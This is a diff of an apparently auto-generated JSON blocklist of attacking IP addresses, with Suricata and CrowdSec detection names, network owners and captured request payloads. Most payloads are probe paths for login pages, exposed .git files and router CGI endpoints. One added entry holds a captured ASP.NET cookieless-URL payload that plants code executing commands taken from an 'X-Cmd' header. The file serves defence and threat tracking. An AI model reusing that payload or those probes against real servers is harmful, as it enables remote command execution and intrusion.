@@ -1,118 +1,13 @@
 {
-  "generated_at": "2026-12-24T13:00:00Z",
+  "generated_at": "2026-12-25T01:00:00Z",
   "ttl_days": 7,
   "scope": "all",
   "counts": {
-    "total": 191,
-    "v4": 186,
+    "total": 194,
+    "v4": 189,
     "v6": 5
   },
   "items": [
-    {
-      "ip": "172.235.235.248",
-      "family": "v4",
-      "first_seen": "2026-12-17T20:00:00Z",
-      "last_seen": "2026-12-17T20:00:00Z",
-      "scenarios": [
-        "suricata/SURICATA HTTP unable to match response to request"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "63949",
-      "asn_name": "AKAMAI-LINODE-AP - Akamai Connected Cloud",
-      "asn_prefix": "172.235.224.0/20",
-      "tags": [
-        "mwl:cdn=\"akamai\""
-      ]
-    },
-    {
-      "ip": "150.40.126.78",
-      "family": "v4",
-      "first_seen": "2026-12-17T18:00:00Z",
-      "last_seen": "2026-12-17T18:00:00Z",
-      "scenarios": [
-        "suricata/ET COMPROMISED Known Compromised or Hostile Host Traffic group 16"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "211619",
-      "asn_name": "MAXKO MAXKO d.o.o.",
-      "asn_prefix": "150.40.126.0/24"
-    },
-    {
-      "ip": "24.199.108.14",
-      "family": "v4",
-      "first_seen": "2026-12-17T17:00:00Z",
-      "last_seen": "2026-12-17T17:00:00Z",
-      "scenarios": [
-        "suricata/SURICATA TLS invalid SNI length"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "24.199.96.0/20"
-    },
-    {
-      "ip": "104.23.160.180",
-      "family": "v4",
-      "first_seen": "2026-12-17T14:00:00Z",
-      "last_seen": "2026-12-17T14:00:00Z",
-      "scenarios": [
-        "suricata/ET HUNTING X-Forward-For Header Set to localhost"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "13335",
-      "asn_name": "CLOUDFLARENET - Cloudflare, Inc.",
-      "asn_prefix": "104.23.160.0/24",
-      "tags": [
-        "mwl:cdn=\"cloudflare\""
-      ],
-      "payloads": [
-        "GET /"
-      ]
-    },
-    {
-      "ip": "72.255.18.77",
-      "family": "v4",
-      "first_seen": "2026-12-17T13:00:00Z",
-      "last_seen": "2026-12-17T13:00:00Z",
-      "scenarios": [
-        "suricata/ET EXPLOIT HackingTrio UA (Hello, World)"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "9541",
-      "asn_name": "CYBERNET-AP - Cyber Internet Services (Pvt) Ltd.",
-      "asn_prefix": "72.255.18.0/24",
-      "payloads": [
-        "POST /GponForm/diag_Form?images/"
-      ]
-    },
-    {
-      "ip": "35.203.211.241",
-      "family": "v4",
-      "first_seen": "2026-12-17T21:00:00Z",
-      "last_seen": "2026-12-17T21:00:00Z",
-      "scenarios": [
-        "suricata/SURICATA SMB malformed request dialects"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "396982",
-      "asn_name": "GOOGLE-CLOUD-PLATFORM - Google LLC",
-      "asn_prefix": "35.203.211.0/24",
-      "tags": [
-        "mwl:cloud=\"gcp\""
-      ]
-    },
     {
       "ip": "172.212.226.229",
       "family": "v4",
@@ -3549,6 +3444,7 @@
         "suricata"
       ],
       "asn": "20895",
+      "asn_name": "UGTEL \"Yuzhniy TELECOM\" ltd.",
       "asn_prefix": "185.20.132.0/23",
       "payloads": [
         "POST /cgi-bin/luci/;stok=/locale?form=country"
@@ -3804,6 +3700,7 @@
         "suricata"
       ],
       "asn": "131627",
+      "asn_name": "Peicity-AS-TW - Peicity Digital Cable Television., LTD",
       "asn_prefix": "101.3.106.0/23",
       "payloads": [
         "POST /cgi-bin/ViewLog.asp"
@@ -3843,6 +3740,187 @@
       "asn_prefix": "35.210.0.0/16",
       "tags": [
         "mwl:cloud=\"gcp\""
+      ]
+    },
+    {
+      "ip": "62.210.142.62",
+      "family": "v4",
+      "first_seen": "2026-12-24T20:00:00Z",
+      "last_seen": "2026-12-24T20:00:00Z",
+      "scenarios": [
+        "crowdsec/http-admin-interface-probing",
+        "crowdsec/http-probing",
+        "crowdsec/http-technology-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "12876",
+      "asn_name": "AS12876 Scaleway SAS",
+      "asn_prefix": "62.210.0.0/16",
+      "payloads": [
+        "GET /admin/index.html",
+        "GET /+CSCOE+/logon.html",
+        "GET /remote/login",
+        "GET /",
+        "GET /login",
+        "GET /manage/account/login",
+        "GET /index.html",
+        "GET /cgi-bin/login.cgi",
+        "GET /login.htm",
+        "GET /login.html",
+        "GET /login.jsp",
+        "GET /doc/index.html"
+      ]
+    },
+    {
+      "ip": "40.80.204.65",
+      "family": "v4",
+      "first_seen": "2026-12-24T18:00:00Z",
+      "last_seen": "2026-12-24T18:00:00Z",
+      "scenarios": [
+        "crowdsec/http-cve-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "40.80.0.0/12",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /developmentserver/metadatauploader"
+      ]
+    },
+    {
+      "ip": "45.141.233.27",
+      "family": "v4",
+      "first_seen": "2026-12-24T21:00:00Z",
+      "last_seen": "2026-12-24T21:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN MS Terminal Server Traffic on Non-standard Port"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "201814",
+      "asn_name": "Mevspace MEVSPACE sp. z o.o.",
+      "asn_prefix": "45.141.233.0/24"
+    },
+    {
+      "ip": "172.70.246.247",
+      "family": "v4",
+      "first_seen": "2026-12-24T21:00:00Z",
+      "last_seen": "2026-12-24T21:00:00Z",
+      "scenarios": [
+        "suricata/ET HUNTING X-Forward-For Header Set to localhost"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "13335",
+      "asn_name": "CLOUDFLARENET - Cloudflare, Inc.",
+      "asn_prefix": "172.70.246.0/24",
+      "tags": [
+        "mwl:cdn=\"cloudflare\""
+      ],
+      "payloads": [
+        "GET /.git/config"
+      ]
+    },
+    {
+      "ip": "172.70.246.246",
+      "family": "v4",
+      "first_seen": "2026-12-24T21:00:00Z",
+      "last_seen": "2026-12-24T21:00:00Z",
+      "scenarios": [
+        "suricata/ET HUNTING X-Forward-For Header Set to localhost"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "13335",
+      "asn_name": "CLOUDFLARENET - Cloudflare, Inc.",
+      "asn_prefix": "172.70.246.0/24",
+      "tags": [
+        "mwl:cdn=\"cloudflare\""
+      ],
+      "payloads": [
+        "GET /.git/HEAD"
+      ]
+    },
+    {
+      "ip": "35.203.210.244",
+      "family": "v4",
+      "first_seen": "2026-12-24T16:00:00Z",
+      "last_seen": "2026-12-24T16:00:00Z",
+      "scenarios": [
+        "suricata/SURICATA SMB malformed request dialects"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "396982",
+      "asn_name": "GOOGLE-CLOUD-PLATFORM - Google LLC",
+      "asn_prefix": "35.203.210.0/24",
+      "tags": [
+        "mwl:cloud=\"gcp\""
+      ]
+    },
+    {
+      "ip": "116.241.42.5",
+      "family": "v4",
+      "first_seen": "2026-12-24T15:00:00Z",
+      "last_seen": "2026-12-24T15:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT Possible ZyXEL P660HN-T v1 RCE (CVE-2017-18368)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "131596",
+      "asn_name": "TBCOM-NET - TBC",
+      "asn_prefix": "116.241.40.0/22",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "209.222.98.192",
+      "family": "v4",
+      "first_seen": "2026-12-24T14:00:00Z",
+      "last_seen": "2026-12-24T14:00:00Z",
+      "scenarios": [
+        "suricata/SERVER-WEBAPP Microsoft IIS ASP.NET cookieless URL rewrite attempt"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "23470",
+      "asn_name": "RELIABLESITE - ReliableSite.Net LLC",
+      "asn_prefix": "209.222.98.0/24",
+      "payloads": [
+        "GET /(X(A))/NvYIzV:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8Dim%20o=CreateObject(%E2%80%9CWScript.Shell%E2%80%9D).Exec(HttpContext.Current.Request.Headers(%E2%80%9CX-Cmd%E2%80%9D))%E2%80%A8r.Write(o.StdOut.ReadAll()):r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9680.1646\u2026"
+      ]
+    },
+    {
+      "ip": "165.154.11.140",
+      "family": "v4",
+      "first_seen": "2026-12-24T14:00:00Z",
+      "last_seen": "2026-12-24T14:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN MS Terminal Server Traffic on Non-standard Port"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "135377",
+      "asn_name": "UCLOUD-HK-AS-AP - UCLOUD INFORMATION TECHNOLOGY (HK) LIMITED",
+      "asn_prefix": "165.154.11.0/24",
+      "payloads": [
+        "\u00033.\\xe0Cookie: mstshash=Administrator"
       ]
     }
   ]
